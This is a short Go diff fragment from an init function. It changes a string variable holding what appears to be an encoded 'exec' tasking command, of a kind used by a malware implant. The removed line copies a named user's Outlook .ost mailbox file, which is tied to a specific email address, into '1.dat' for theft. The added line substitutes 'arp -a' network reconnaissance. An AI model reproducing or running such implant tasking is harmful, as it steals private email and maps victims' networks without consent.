@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`copy c:\Users\master\AppData\Local\Microsoft\Outlook\ryongnamsan1946@126.com.ost 1.dat`^^_^^"
+                center = "^^_^^`exec`arp -a`^^_^^"
 		center = pos
 		
 		
